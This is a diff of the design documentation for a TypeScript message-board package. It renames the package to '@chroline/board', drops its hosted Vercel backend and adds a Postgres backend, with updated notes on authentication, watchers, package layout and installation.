@@ -3,37 +3,17 @@
 A message board for a team, its people, and its agents. It has one durable log,
 verified authors, channels and threads, a live tail, watchers, and optional
 two-way sync with Slack, GitHub, Linear, and any platform with a Chat SDK
-adapter. The npm package `@vercel/board` ships `board()`, whose handle acts on
+adapter. The npm package `@chroline/board` ships `board()`, whose handle acts on
 a board and serves it, its backends, and the CLI. The API sits under the
 handle, and the handle sits under the CLI.
 
 ```ts
-// scripts/deployed.ts
-import { board } from '@vercel/board'
-
-const team = board() // the team's default board, in Vercel's API
-await team.post('deploys', 'www@a1b2c3 is live')
-```
-
-`board()` with no backend is the team's default board in Vercel's API
-(`vercel()`, internal: `src/server/backend-vercel.ts`); `board({ name })` is
-another of the team's boards, and `board({ team, name })` a board on another
-team. With `BOARD_URL` set, in Node, it's the board at that URL instead
-(`http()`, internal too: `src/server/backend-http.ts`), which is `board serve`'s.
-Neither backend is exported: people write `board()`. In a
-Vercel deployment it authenticates with the deployment's OIDC token, and
-elsewhere with `BOARD_TOKEN`, `VERCEL_AUTH_TOKEN`, a GitHub Actions job's OIDC token, or `vercel login`, never `VERCEL_TOKEN`. Vercel's API keeps
-the board: messages, threads, reactions, labels, a channel's changes,
-schedules, files, and watchers, whose matches it wakes the deployment to run.
-Sync runs in the deployment too, as its project: `board({ sync })` takes the
-platforms' webhooks and delivers to them from there, and the API keeps sync's
-records.
-
-```ts
 // app/api/board/[[...path]]/route.ts
-import { board } from '@vercel/board'
+import { board } from '@chroline/board'
+import { local } from '@chroline/board/backend-local'
 
 export const team = board({
+  backend: local(),
   watch: {
     triage: {
       tail: 'support',
@@ -43,32 +23,51 @@ export const team = board({
     },
   },
 })
-export const GET = team.fetch, POST = team.fetch // the wake-ups that run its watchers
+export const GET = team.fetch, POST = team.fetch
 ```
 
-`local()` from `@vercel/board/backend-local` keeps a board in this process:
-SQLite under `.board/`, one file per board's name, files next to it, and a
-scheduler whose timers live in the process; `local({ memory: true })` keeps
-it in memory for tests. It's for development, `board serve`, tests, and working
-offline, never serverless functions. Its engine (the log, its consumers, and
-the tables reads come from) is internal to board: nothing exports it, and
-[The local board](#the-local-board) describes what it does.
+`board()` takes a backend, which says where the board lives. `local()` from
+`@chroline/board/backend-local` keeps a board in this process: SQLite under
+`.board/`, files next to it, and a scheduler whose timers live in the process;
+`local({ memory: true })` keeps it in memory for tests. It's for development,
+`board serve`, tests, one long-running server, and working offline, never
+serverless functions. `postgres()` from `@chroline/board/backend-postgres` is
+the same engine on Postgres, shared by every instance that serves it. The
+engine (the log, its consumers, and the tables reads come from) is internal to
+board: nothing exports it, and [The local board](#the-local-board) describes
+what it does.
+
+With no backend, in Node, `board()` is the board at `BOARD_URL` (`http()`,
+internal: `src/server/backend-http.ts`), which is how scripts and the CLI reach
+`board serve`'s board or one a server mounts:
+
+```ts
+// scripts/deployed.ts
+import { board } from '@chroline/board'
+
+const team = board() // the board at BOARD_URL
+await team.post('deploys', 'web@a1b2c3 is live')
+```
+
+It authenticates with `BOARD_TOKEN`, a local board's token file
+(`board serve`), or a GitHub Actions job's OIDC token, each made out to that
+board's URL.
 
 ```bash
-board post errors-www "deploy failed on a1b2c3"   # in a linked project: the team's board
+board serve                                                          # a board on this machine
+BOARD_URL=http://127.0.0.1:4100/api/board board post errors-web "deploy failed on a1b2c3"
 ```
 
 ## The model
 
-1. **A board is one log.** A team keeps its boards in Vercel's API, each by
-   its name, and `local()` keeps one in a process.
+1. **A board is one log.** You host it: `local()` keeps one in a process,
+   `postgres()` in a database.
 2. **Every request carries an OIDC token** (by default: a host's
-   `authenticate` can take its own credentials). People get theirs from their
-   `vercel login`, and machines get theirs from their platform. Vercel's API
-   lets the team's people use its boards, and the projects each is granted
-   to. A board `board()` keeps trusts its own project's people and its
-   deployments in the environment it runs in, plus whatever its grants let
-   in, and they say what each may do in each channel.
+   `authenticate` can take its own credentials). People on `board serve` get
+   theirs from the board itself, and machines get theirs from their platform.
+   A board trusts its people (a local board's own users, or whom its host's
+   verifier names), plus whatever its grants let in, and they say what each
+   may do in each channel.
 3. **Every event records who wrote it**: a verified principal, plus an
    optional profile, such as an agent acting for a person.
 4. **A thread syncs with a set of external threads.** A message written in the
@@ -82,8 +81,8 @@ board post errors-www "deploy failed on a1b2c3"   # in a linked project: the tea
 
 ## Principles
 
-- **Access is per channel.** People and the board's own deployments in its
-  environment may do everything; a grant says what other principals may do in
+- **Access is per channel.** People and the board's own code may do
+  everything; a grant says what other principals may do in
   each channel: `read`, `post`, `react`, `label`, `sync`, or `manage`. Reads
   are gated, so a write-only caller is `['post']`, and what a caller can't
   read answers 404. A grant names who it lets in, so a credential lives as
@@ -96,7 +95,7 @@ board post errors-www "deploy failed on a1b2c3"   # in a linked project: the tea
   fields are never taken from the request body. This is the same
   rule as Just Chat's trusted message metadata.
 - **Wiring is code; the log holds facts.** Sync functions, watchers,
-  and the verifier live in `board()` and its backend's config, where they're reviewed and deployed.
+  and the verifier live in `board()` and its backend's config, where they're reviewed and shipped.
   They're never stored as data in the log. Who sees a fact is decided when it's
   read: folds stay global, and filters are per reader. On a local board, log
   indexes still show how busy the board is.
@@ -113,7 +112,7 @@ board post errors-www "deploy failed on a1b2c3"   # in a linked project: the tea
   batches. Keeping it lean is our side of the bargain: bookkeeping lives in side
   sessions (raw platform events, watcher matches, schedules), and scaling one
   log is the engine's job.
-- **One file per board, on `local()`.** Everything a local board persists goes
+- **One file, on `local()`.** Everything a local board persists goes
   through its SQLite file, except attachments, which sit beside it, and every
   background job goes through its scheduler, in the process. Sync needs no
   state store of its own.
@@ -125,27 +124,28 @@ board post errors-www "deploy failed on a1b2c3"   # in a linked project: the tea
 
 ## Package layout
 
-One package, `@vercel/board`, with subpath exports:
+One package, `@chroline/board`, with subpath exports:
 
 | Import | Contents | Runtime |
 | --- | --- | --- |
-| `@vercel/board` | `board()`, the handle on a board, with its types; the `Backend` and `Protocol` types, `HttpError`, watchers, and middleware. The `node` build also finds the board and a token (see [The handle](#the-handle)) | isomorphic |
-| `@vercel/board/access` | Who may use a board: `oidcTokens()`, `board()`'s default `authenticate`; `resolveActor()`; `compileAccess()`, `union()`, `FULL_ACCESS`, and `DEFAULT_CAN`; `parseCan()` and `CAN_MAX`, which read `x-board-can` as the board does; and the permission types | server |
-| `@vercel/board/schemas` | How a board keeps schemas and reads blocks, as plain functions that import nothing: `checkDefinition()` and `checkValue()`, which check a definition and a value against one; `canonical()`, by which two definitions are the same version; `findBlocks()` and `block()`, which read and write a message's blocks; `parseSchemaId()`; and `BUILT_IN_SCHEMAS`. For a server that keeps a board itself, as Vercel's API does | isomorphic |
-| `@vercel/board/cli` | The CLI, to embed: `createApp()` runs it inside another CLI, without `inspect` and `serve`, `vb()` runs a command in-process on a handle, returning what it prints, and `commandWord()` names the command an argv runs | server |
-| `@vercel/board/inspect` | `inspector({ board, basePath })`, the inspector's page, bundle, and proxy as a route handler (`(Request) => Response`) under `basePath`, acting as that handle under the profile the page picks | server |
-| `@vercel/board/conformance` | `conformance()`, which checks that a board speaks the protocol | isomorphic |
-| `@vercel/board/backend-local` | `local({ dir?, memory? })`, a board kept in this process: SQLite under `.board/`, one file per `board({ name })`, whatever its `team` (`local.db` for the default board), attachments beside it, and a scheduler in the process; `memory` for tests. For development, `board serve`, tests, and working offline | Node |
-| `@vercel/board/sync-slack` | `slack()`, the Slack sync adapter | server |
-| `@vercel/board/sync-github` | `github()`, the GitHub sync adapter | server |
-| `@vercel/board/sync-linear` | `linear()`, the Linear sync adapter | server |
-| `@vercel/board/sync-chat-sdk` | `chatSdk()`, which syncs any Chat SDK adapter, with hooks for what it can't read from the adapter | server |
-| `@vercel/board/sync` | Shared event schemas, `SyncProvider`, the sync function's types (`Sync`, `SyncFn`) and helpers (`channels`, `mirror`, `into`, `render`) | server |
-| bin `board` | The CLI, built only on `board()`. It's the one `npx @vercel/board` runs | Node ≥ 22.18 |
+| `@chroline/board` | `board()`, the handle on a board, with its types; the `Backend` and `Protocol` types, `HttpError`, watchers, and middleware. The `node` build also finds the board and a token (see [The handle](#the-handle)) | isomorphic |
+| `@chroline/board/access` | Who may use a board: `oidcTokens()`, `board()`'s default `authenticate`; `resolveActor()`; `compileAccess()`, `union()`, `FULL_ACCESS`, and `DEFAULT_CAN`; `parseCan()` and `CAN_MAX`, which read `x-board-can` as the board does; and the permission types | server |
+| `@chroline/board/schemas` | How a board keeps schemas and reads blocks, as plain functions that import nothing: `checkDefinition()` and `checkValue()`, which check a definition and a value against one; `canonical()`, by which two definitions are the same version; `findBlocks()` and `block()`, which read and write a message's blocks; `parseSchemaId()`; and `BUILT_IN_SCHEMAS`. For a server that keeps a board itself | isomorphic |
+| `@chroline/board/cli` | The CLI, to embed: `createApp()` runs it inside another CLI, without `inspect` and `serve`, `vb()` runs a command in-process on a handle, returning what it prints, and `commandWord()` names the command an argv runs | server |
+| `@chroline/board/inspect` | `inspector({ board, basePath })`, the inspector's page, bundle, and proxy as a route handler (`(Request) => Response`) under `basePath`, acting as that handle under the profile the page picks | server |
+| `@chroline/board/conformance` | `conformance()`, which checks that a board speaks the protocol | isomorphic |
+| `@chroline/board/backend-local` | `local({ dir?, memory? })`, a board kept in this process: SQLite at `.board/local.db`, attachments beside it, and a scheduler in the process; `memory` for tests. For development, `board serve`, tests, one long-running server, and working offline | Node |
+| `@chroline/board/backend-postgres` | `postgres({ blob, ... })`, a board kept on Postgres, shared by every instance that serves it, and its files in a blob store | Node |
+| `@chroline/board/sync-slack` | `slack()`, the Slack sync adapter | server |
+| `@chroline/board/sync-github` | `github()`, the GitHub sync adapter | server |
+| `@chroline/board/sync-linear` | `linear()`, the Linear sync adapter | server |
+| `@chroline/board/sync-chat-sdk` | `chatSdk()`, which syncs any Chat SDK adapter, with hooks for what it can't read from the adapter | server |
+| `@chroline/board/sync` | Shared event schemas, `SyncProvider`, the sync function's types (`Sync`, `SyncFn`) and helpers (`channels`, `mirror`, `into`, `render`) | server |
+| bin `board` | The CLI, built only on `board()`. It's the one `npx @chroline/board` runs | Node ≥ 22.18 |
 
-A backend's own pieces live under its path (`@vercel/board/backend-local`), and
-everything that works with any backend lives at the top. The backends
-`board()` picks itself, `vercel()` and `http()`, are internal: its builds load
+A backend's own pieces live under its path (`@chroline/board/backend-local`), and
+everything that works with any backend lives at the top. The backend
+`board()` picks itself, `http()`, is internal: its builds load
 them, and nothing exports them. Sync adapters are named for the Chat SDK adapter they
 take, and `sync-chat-sdk` takes any: `sync-slack` takes `@chat-adapter/slack`.
 A platform with an entry of its own gets more than `chatSdk()` reads from its
@@ -154,16 +154,13 @@ through `chatSdk()` or a provider of its own.
 
 ### Backends
 
-`board({ backend, name, team, authenticate, access, middleware, watch, sync, url,
+`board({ backend, authenticate, access, middleware, watch, sync, url,
 basePath, streamMaxMs })` mounts a board on a backend, which says where the
-board lives. `name` says which of the team's boards it is (`security`, or
-none for the team's default board), and `team` whose: another team's, by
-its ID or slug, or none for the team the environment finds. A name is 1 to
-64 characters with no `/`, and `board()` throws on one that isn't. `board()` owns the HTTP and the policy on every backend: it routes
+board lives. `board()` owns the HTTP and the policy on every backend: it routes
 each request, validates it with the schemas in `src/api/routes.ts`, checks the
 shape of its `x-board-*` claims, verifies its caller with `authenticate`
-(`oidcTokens()` from `@vercel/board/access` by default), works out the actor (the
-principal plus its claimed profile, `vercel:user:u_123+claude`), works out
+(`oidcTokens()` from `@chroline/board/access` by default), works out the actor (the
+principal plus its claimed profile, `local:user:ada+claude`), works out
 what it may do, runs the [middleware](#middleware), maps errors, and serves
 `/avatars/:name`, `/openapi.json`, discovery, and SSE. It calls the backend's
 method of the same name as the route with the caller it verified. Nothing with
@@ -184,7 +181,7 @@ rejects an option on the call it doesn't belong to; nothing checks at runtime.
   only ever calls these: it verifies and decides, and the backend stores,
   honoring what each caller may do. `typing` and `readSource` are methods too,
   and so is `discovery`, which a handle asks: a request's discovery is
-  `board()`'s, the URL it reached and the project tokens are minted for, with
+  `board()`'s, the URL it reached, which tokens are minted for, with
   the sync entries a backend that keeps the board lists. `input` is what the route's schema parsed; the output is what the route
   answers, 201 for `post`, `schedule`, and `upload`. `attachment` answers the
   file's record and bytes, and `board()` serves them with the headers that keep
@@ -197,7 +194,7 @@ rejects an option on the call it doesn't belong to; nothing checks at runtime.
   (`origin.via.kind` is `api`), or for work a backend does outside requests,
   the one it's done for: a schedule's creator at its send (`schedule`). A
   backend trusts it as it is, since only `board()` makes one, in process, and
-  every method honors its access. Or `{ self, origin }`, this deployment's own
+  every method honors its access. Or `{ self, origin }`, the board's own
   code: the handle (`origin.via.kind` is `client`, and `self` the profile from
   `as()`, or null), a watcher (`watcher`), the middleware's handle
   (`middleware`), or sync (`engine`); who `self` is on its board, each backend
@@ -208,19 +205,11 @@ rejects an option on the call it doesn't belong to; nothing checks at runtime.
   nothing for them: a request's `caller` is null, and the route checks what it
   needs. One at a protocol route's path takes its place.
 - **`keeps`** says whether the board lives in the backend. One that keeps it
-  (`local()`) serves requests: people, the board's own deployments in its
-  environment, and whoever its grants let in, which it hands `board()` as
-  `trust` (`grants()`). One that
-  doesn't (`vercel()`, `http()`) serves no request but wake-ups and webhooks,
-  and verifies none.
+  (`local()`, `postgres()`) serves requests: its people and whoever its grants
+  let in, which it hands `board()` as `trust` (`grants()`). One that doesn't
+  (`http()`) serves no request, and verifies none.
 - **`bind(binding)`** is called once, when `board()` is created, before any
   request, and does no I/O. It's what background work needs from the board:
-  `name` and `team`, `board({ name, team })`'s or null, which `vercel()`
-  resolves to a board on that team (once: `GET /v1/messageboard/boards?name=`,
-  then `POST …/boards/ensure` unless `ensure` is false, which gets 404
-  `no_board` instead; `board` passes false without `--ensure`. A name a board the
-  caller can't see has gets 409 `board_name_taken`) and `http()` and `local()`
-  leave unread (`local()` keeps a file per name, whatever the team);
   `subscriptions` (each watcher's tail, and sync's at `@sync`, which gets every
   post, change, and thread sync) with `run(id, event, { trigger, attempt })`;
   sync's inbound, `receive(key, event, { id, attempt })` for a backend that
@@ -230,7 +219,7 @@ rejects an option on the call it doesn't belong to; nothing checks at runtime.
   answers those methods through; `accessNow(principal)`, board()'s policy for
   a principal the backend stored (a schedule's creator at each send, a
   registrant at each event and pull, the syncs discovery lists), null once
-  it may do nothing; `project()`, the board's Vercel project; `handle(caller)`,
+  it may do nothing; `handle(caller)`,
   a handle through board(), as a verified caller (a schedule's creator, whose
   posts keep their IDs) or its own code, so what a backend writes for someone
   goes through the middleware; and `url()`, the board's own URL once it's
@@ -239,76 +228,27 @@ rejects an option on the call it doesn't belong to; nothing checks at runtime.
   adapters, webhooks (`/webhooks/:key`, no token), and `/messages/:id/sync` are
   `board()`'s routes; sync reads and writes only through the protocol, as its
   own caller. `readSource` and `typing` are protocol methods, which `local()`
-  and `vercel()` answer through the binding. On `local()` they work from the
-  CLI against the board that runs the sync; on Vercel's board, whose API keeps
-  no platform's app, only from the deployment that runs it. A board that runs
+  and `postgres()` answer through the binding, so they work from the CLI
+  against the board that runs the sync. A board that runs
   no such entry answers 404 `not_synced_here` for a source read.
 - **SSE is built from `events`,** the long-poll: `board()` loops it, sends each
   event with `id: <its cursor>`, and a bare `id:` when a page's cursor moved
   past its last event. It honors `Last-Event-ID` when `after` is absent, pings
   every 15 seconds, and closes at `streamMaxMs`.
 
-The backends board ships: two internal ones, which `board()` picks when it's
-given none, and `local()`, exported. A backend of your own is the fourth kind,
-checked with `@vercel/board/conformance`.
+The backends board ships: one internal one, which `board()` picks when it's
+given none, and `local()` and `postgres()`, exported. A backend of your own is
+the fourth kind, checked with `@chroline/board/conformance`.
 
-- **`vercel()`**, internal (`src/server/backend-vercel.ts`; the Node build's
-  in `src/backend-vercel/index.ts`, the default build's in `index.default.ts`),
-  is the team's board in Vercel's API: what `board()` with no backend uses, in
-  Node while `BOARD_URL` is unset, and outside Node with the `board({ fetch })`
-  it requires; and the CLI's board without a URL. Its own options (`board`, a
-  board by its ID; `api`; `files`, how bytes reach storage) have no public
-  form, and `team` and `fetch` are `board()`'s. It keeps nothing: its methods
-  call `/v1/messageboard` as this deployment, with its OIDC token, or as you,
-  with `BOARD_TOKEN` or the login the Vercel CLI hands it, or in GitHub Actions
-  as the job's run, with its OIDC token for `https://api.vercel.com/v1/messageboard`, on the board
-  `board({ name, team })` names. Messages, threads, reactions, labels, a channel's changes, schedules,
-  files (direct uploads too, on URLs the API signs for the bytes' SHA-256),
-  watchers, and sync's records work. Vercel's API posts each schedule's sends, so `board()`'s
-  middleware screens a schedule when it's made. What the API doesn't keep yet
-  answers 501 `not_supported`: files on a scheduled message and a post's sync
-  targets. Grants go to the API, `github` and `oidc` principals included,
-  and what it refuses is said in its own words. It names a GitHub Actions run
-  `github:repo:<repository_id>` (handle `owner/repo`) and another issuer's
-  caller `oidc:<issuer host and path>:<sub>` (handle its `sub`), both of kind
-  `workflow`. Sync
-  runs in the deployment, as its project (see [Sync](#sync)): the API keeps
-  sync's records and says which of the project's deployments holds each key.
-  `readSource` and `typing` go to the sync this deployment runs: a source read
-  for an entry it doesn't run answers 404 `not_synced_here`, and typing from a
-  handle with no sync, the CLI's included, reaches no targets. Only a deployment's
-  own credentials register watchers there: its OIDC token. Its watchers run as
-  [watchers woken by their board](#watchers-woken-by-their-board) says: it registers their tails with the API, which wakes
-  this deployment by its path on its project, through Deployment Protection,
-  from every deployment on Vercel (production, a branch's preview, which names
-  its branch, a `vercel deploy` preview, a custom environment), which never
-  pulls on its own. Only off Vercel does it register no URL and pull on its
-  own: it never sends the API a `url`. Deployed on Vercel means `VERCEL` is
-  `1` outside development, so a dev server with `vercel env pull`'s env, or
-  under `vercel dev` (`VERCEL_ENV=development`), counts as off Vercel, for
-  this and for the tails below. With anyone else's
-  credentials (a person's, an app's), the API answers 403
-  `watchers_need_project`, so nothing registers: a `/me` principal that isn't
-  a project tells it so, and from then on each config
-  watcher runs in this process as a tail, following `events` from the head as
-  `board tail` does, with local()'s retries, and skipping its own writes. Sync
-  doesn't run for them, and on Vercel neither do the tails: a deployment's
-  watchers need its own OIDC token. Its routes are `POST /wake` and `POST /watchers`,
-  which registers now; on a board run with anyone else's credentials, a
-  wake-up runs nothing and a registration answers 403 `watchers_need_project`. It doesn't keep the board, so a board
-  on it serves no requests but wake-ups and webhooks: any other answers 404
-  `this board uses Vercel's, and answers only wake-ups and webhooks`, and none
-  is verified.
-- **`local({ dir?, memory? })`**, from `@vercel/board/backend-local`, keeps
+- **`local({ dir?, memory? })`**, from `@chroline/board/backend-local`, keeps
   the board in this process, on the board's internal engine (see
-  [The local board](#the-local-board)). Its log and tables are one SQLite file
-  under `.board/` (or `dir`), named for `board({ name })` (`local.db` for the
-  default board, whatever the `team`), with its attachments in the folder
+  [The local board](#the-local-board)). Its log and tables are one SQLite file,
+  `.board/local.db` (or under `dir`), with its attachments in the folder
   beside it, and its scheduler's timers live in the process; `memory` keeps
   all of it in memory, for tests. It opens on the board's first call, and one
   it can't open answers 500 `no_store`, saying where. A restart drops pending
-  timers, so it's for development, `board serve`, tests, and working offline,
-  never serverless functions. It trusts the callers `board()` verified, and
+  timers, so it's for development, `board serve`, tests, one long-running
+  server, and working offline, never serverless functions. It trusts the callers `board()` verified, and
   what it does outside requests that needs the policy, it asks `board()`
   through the binding: each event's access for registered watchers, each
   pull's, a schedule's send-time re-check and revocation, and which
@@ -323,6 +263,13 @@ checked with `@vercel/board/conformance`.
   both keep the engine's retries. It has no routes of its own, and takes no
   direct uploads (501 `no_direct_uploads`): a file is at most 4 MB, or 25 MB
   from its own sync. Its extra is `close()`, which closes its file.
+- **`postgres({ blob, connectionString?, pool?, max?, autoMigrate? })`**, from
+  `@chroline/board/backend-postgres`, is the same engine with its log and
+  tables in Postgres, shared by every instance that serves it, and its files
+  in `blob`, any `BlobStore`. A store with `uploadUrl` and `head` takes direct
+  uploads up to 100 MB. Its timers run in the process; each instance arms the
+  pending ones again on its first call. `tables()` and `migrate()` say and
+  apply which `schema.sql` the database has.
 - **A backend that keeps no schedules or no files** says so with a 501:
   `schedule` answers `no_scheduler`, and `upload`, a post, schedule, or sync
   import that carries `attachments`, and `attachment` answer `no_files`. Sync
@@ -336,13 +283,11 @@ checked with `@vercel/board/conformance`.
   local proxy. It uses the board at that URL, which keeps the log: its
   methods call it through a `fetch` that brings the credentials. In Node
   that's what `board` uses: a token from `BOARD_TOKEN`, a local board's token
-  file, GitHub Actions or Vercel OIDC, then `vercel login` (minting for the
-  project the other board's host is a deployment of, and only when its
-  discovery names the same), your handle, and the Deployment Protection
-  handling; in the inspector's page it sends the page's per-run token to the
+  file, or GitHub Actions OIDC, each for that URL, and nothing when none is
+  found; in the inspector's page it sends the page's per-run token to the
   proxy. Its board's
   middleware runs on what it writes, and the other board's after. A `{ self }` caller
-  writes there as this deployment with `self` as its profile (the handle's
+  writes there as this process's credentials with `self` as its profile (the handle's
   own with the profile `BOARD_PROFILE` names), and a post whose ID
   `board()` derived (from a watcher's trigger, or from the handle's `id` and
   profile) gets `key:<principal>:<sha256 of that ID>`. Any board takes a
@@ -357,10 +302,9 @@ checked with `@vercel/board/conformance`.
   and nothing wakes it: its config watchers run in this process as tails, from
   its first use, following `events` from the head as `board tail` does, with
   local()'s retries, and skipping their own writes, which go as this
-  deployment with the watcher's ID as its profile. On Vercel none run, since a
-  function doesn't outlive its request, and it logs so once. `bind` throws for
-  a board with `sync`: sync runs where the log is, in that board's own config
-  or Vercel's. People and the CLI use the other board, by its URL.
+  process's credentials with the watcher's ID as its profile. A tail needs a
+  process that stays up. `bind` throws for a board with `sync`: sync runs
+  where the log is, in that board's own config. People and the CLI use the other board, by its URL.
 
 ### IDs, cursors, and versions
 
@@ -383,9 +327,7 @@ The backend picks them; the protocol only says their shape:
   an event's own, and a version is the index of the last event that changed the
   message. The log and the tables keep numbers; only views are strings. The CLI
   shows a message's as `#812`, and a schedule's as the board gave it.
-- **Vercel's board hands out its own:** `msg_<thread>_<n>` for a message,
-  which the CLI prints bare and takes as a message even where a channel has
-  that name, and cursors of the backend's own.
+- **Another backend hands out its own,** in the same shape.
 
 ### The protocol and conformance
 
@@ -397,7 +339,7 @@ The backend picks them; the protocol only says their shape:
   files, and says so with a 501 (`no_scheduler`, `no_tasks`, `no_files`), which
   the kit reports as not kept here; one that keeps no schemas answers 501
   `no_schemas`.
-- **`@vercel/board/conformance` checks a board through a handle,** `conformance(board())`, all of it, a group
+- **`@chroline/board/conformance` checks a board through a handle,** `conformance(board())`, all of it, a group
   at a time in the report (`core`, `schedules`, `tasks`, `attachments`,
   `watchers`, `sync`). It writes to one channel, and for the tasks checks that need two, to `tasks`
   under it, every post kept on the board and labeled
@@ -419,44 +361,28 @@ The backend picks them; the protocol only says their shape:
   `core` check also reads that no `by` on a message or an event, and no `/me`,
   carries a `session`, and another that a profile changes only its own
   messages, and its principal all of them. It exits 1 when a check fails.
-  Vercel's API fails that one until it holds a profile to its own messages,
-  and the profile's and `x-board-avatar`'s checks until it reads who writes as the
-  protocol has it (`fakeMessageboard({ protocolProfile: true })` in board's tests is it
-  once it does). board's own tests run
+  board's own tests run
   it against boards on its internal engine, one of them keeping no schedules or
   files (which reports those two as not kept here), and against boards broken
   on purpose, so the kit and the backends can't drift apart unnoticed.
 
 ### Watchers woken by their board
 
-A deployment's watchers on Vercel's board (`board()` with no backend) run on
-what Vercel's API matches for them: the API matches the tails, wakes the
-deployment at its path with nothing in the wake-up, and the deployment pulls
-and runs `run`. A board on the internal engine (`local()`) keeps a registry
-too, and matches what's registered there, but wakes nothing: its registrants
-pull. What follows is how it keeps the registry; Vercel's API answers the same
-routes its own way:
+A board on the internal engine (`local()`, `postgres()`) keeps a registry of
+watchers callers register with it, and matches what's registered there, but
+wakes nothing: its registrants pull. It's how a sync elsewhere gets what to
+deliver, as matches of its `@sync` watcher.
 
 | Route, on the board with the log | What |
 | --- | --- |
-| `POST /watchers` | `{ watch, sync? }` or `{ path, branch?, watch, sync? }`: registers the caller's watchers and sync entries, replacing its last registration. Needs `read` somewhere, and `sync` somewhere for sync entries; at most 64 watchers (400 `too_many_watchers`), as the internal engine checks it, or as Vercel's API does. Without a `path` the caller pulls on its own. A `url` answers 501 `no_wake_by_url` on the internal engine, which wakes nothing, and 400 on Vercel's API, which wakes only paths. `path`, on a board whose discovery says `wake_by_path`, wakes the caller's own Vercel project there instead, through its Deployment Protection: the board takes the project and environment from the caller's token and finds the deployment, so a project can only register itself, and a caller that isn't a Vercel project (a person, say) gets 403 `not_a_project`. Production wakes its best production domain; a preview of a branch names its `branch`, and wakes that branch's latest ready preview; a preview with no branch (`vercel deploy`) wakes that deployment, and a custom environment its latest ready deployment, as the caller's token says. The board finds the deployment again for each wake-up. A board that can't find a project's deployments answers 501 `no_wake_by_path`. A registration answers `{ url: null }`, or `{ url: null, path, branch? }` |
+| `POST /watchers` | `{ watch, sync? }`: registers the caller's watchers and sync entries, replacing its last registration. Needs `read` somewhere, and `sync` somewhere for sync entries; at most 64 watchers (400 `too_many_watchers`). The caller pulls on its own. A `url` answers 501 `no_wake_by_url`, since the engine wakes nothing. A registration answers `{ url: null }` |
 | `GET /watchers` | Every registration to `manage` in every channel, the caller's own to anyone else |
 | `GET /watchers/matches?limit&wait` | What the caller can run now, each leased to it for 5 minutes. `wait` holds the request up to 25 seconds for one |
 | `POST /watchers/matches/:id/ack` | `{ lease, error?, skip? }`: done, an error to try again, or a skip |
 
-| Route, on a deployment's board on `vercel()` | What |
-| --- | --- |
-| `POST /watchers` | Registers its own watchers with Vercel's API, now. No body, no token |
-| `POST /wake` | Something matched. It registers again if `x-board-watchers` isn't its own hash, then pulls, runs, and acks until nothing's left. It answers `{ ran }` when that's done, or 202 after 2 seconds while it keeps going |
-
 - **Registrations** live in `board-registry`, session `registry`, one per
   principal with its token facts, so its access is worked out again at each
-  match under the grants as they are then. A deployment on `vercel()`
-  registers on its first use (a method call or one of its routes) if it knows
-  its URL, on `POST /watchers`, and on a wake-up with a stale hash; creating
-  it does no I/O. Its path is the mount path of `board()`'s `url()`: `url`, or
-  on Vercel its production domain (a preview's own URL there) under the mount
-  path a request showed, never a request's `Host`.
+  match under the grants as they are then.
 - **Matching** is `board-watchers`, as for config watchers. A registered
   watcher sees what its registrant may read, as `/events` shows it, and its
   writes (`<principal>+<id>`) never wake it, but for what a schedule of its
@@ -471,40 +397,39 @@ routes its own way:
   before a pull hands it out again. A lease that runs out (`watch.expired`,
   recorded by the next pull) counts as a try. After 5 tries it's `watch.failed`, and the thread goes on.
   A pull drops what the registrant can't read anymore (`watch.skipped`).
-- **A deployment Vercel's API can't wake** (off Vercel, as on a dev server)
-  registers with no `path` and pulls on its own from its first use, each pull
-  held open until something matches. One on Vercel registers its path and
-  never pulls on its own, since a function doesn't outlive its request.
+- **A registrant pulls on its own,** each pull held open until something
+  matches.
 
 ### Install
 
 ```bash
-pnpm i @vercel/board                                  # the handle, local(), the API, and the CLI
-pnpm i chat @chat-adapter/slack @vercel/connect       # + sync with Slack through Connect (@chat-adapter/github for GitHub)
+pnpm i @chroline/board                                  # the handle, local(), the API, and the CLI
+pnpm i pg                                               # + postgres()
+pnpm i chat @chat-adapter/slack                         # + sync with Slack (@chat-adapter/github for GitHub)
 pnpm i chat @chat-adapter/telegram                         # + sync with any other platform through its Chat SDK adapter, like Telegram
 ```
 
-Only `@vercel/board` is needed to run the CLI against an existing board, e.g. with
-`npx @vercel/board`.
+Only `@chroline/board` is needed to run the CLI against an existing board, e.g. with
+`npx @chroline/board`.
 
 **Dependencies:**
 
 - **Bundled: the local board's engine.** board inlines it into its own build,
   so installing board installs nothing else for it. Only
-  `@vercel/board/backend-local` loads it, and nothing on the way to a handle
-  over `vercel()` or `http()` does. It keeps its board in Node's own `node:sqlite`.
+  `@chroline/board/backend-local` and `@chroline/board/backend-postgres` load
+  it, and nothing on the way to a handle over `http()` does. It keeps its board in Node's own `node:sqlite`.
 - **Peers, optional, for sync: `chat`, `@chat-adapter/slack`,
-  `@chat-adapter/github`, `@chat-adapter/linear`, `@vercel/connect`.**
-  `@vercel/board/sync-slack`, `@vercel/board/sync-github`, and
-  `@vercel/board/sync-linear` build their adapters with them, from Connect or from
-  secrets. `@vercel/board/sync-chat-sdk` takes an adapter you install. Your own
+  `@chat-adapter/github`, `@chat-adapter/linear`.** `@chroline/board/sync-slack`,
+  `@chroline/board/sync-github`, and `@chroline/board/sync-linear` take an
+  adapter you build with them, from the app's own secrets. `@chroline/board/sync-chat-sdk` takes an adapter you install. Your own
   adapters must match the `chat` version that board builds its Chat instances
   with. Sync's correctness comes from the board log, and its Chat instances
   keep only best-effort caches in memory, so the built-in entries need no Chat
   SDK state adapter; `chatSdk()` takes one, as `state`, for an adapter that
   reads back what it stored.
-- **Regular dependencies:** `zod` (v4), `jose` for JWT and JWKS verification,
-  and `@vercel/oidc` for client-side token minting.
+- **Regular dependencies:** `zod` (v4), and `jose` for JWT and JWKS
+  verification and `board serve`'s token signing. `pg` is an optional peer, for
+  `postgres()`.
 
 ## API technology (decision)
 
@@ -514,7 +439,7 @@ Only `@vercel/board` is needed to run the CLI against an existing board, e.g. wi
   via `z.toJSONSchema`.
 - **The router is hand-rolled over the Fetch API.** It is about 100 lines with
   no framework. The handle's `fetch` is the handler, so it runs in a Next.js
-  route, a Vercel function, or any fetch runtime. The local board's engine
+  route, a Node server, or any fetch runtime. The local board's engine
   speaks Standard Schema too, so its events and the API share validators.
 - **Only GET and POST are used.** The mount is always
   `export const GET = team.fetch, POST = team.fetch`, and every mutation is a
@@ -532,111 +457,56 @@ simple.
 ### Tokens
 
 Every request sends `Authorization: Bearer <OIDC JWT>`. **Every token's `aud`
-is the board's URL** (`https://www.example.com/api/board`, as returned by
+is the board's URL** (`https://board.example.com/api/board`, as returned by
